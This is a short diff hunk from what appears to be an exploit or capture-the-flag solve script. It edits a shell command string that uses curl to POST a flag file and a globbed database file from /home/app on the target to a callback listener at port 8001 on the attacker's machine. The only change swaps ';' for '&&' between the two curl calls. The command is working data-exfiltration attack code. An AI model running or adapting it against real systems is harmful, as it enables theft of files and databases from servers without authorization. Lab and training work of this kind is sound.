@@ -83,7 +83,7 @@ def main():
     callback_ip = socket.gethostbyname(socket.gethostname())
     callback_command = (
         "curl -fsS --max-time 10 -X POST --data-binary @/home/app/web.txt "
-        f"http://{callback_ip}:8001/webflag; "
+        f"http://{callback_ip}:8001/webflag && "
         "curl -fsS --max-time 10 -X POST --data-binary @$(ls /home/app/instance/*.db) "
         f"http://{callback_ip}:8001/db"
     )
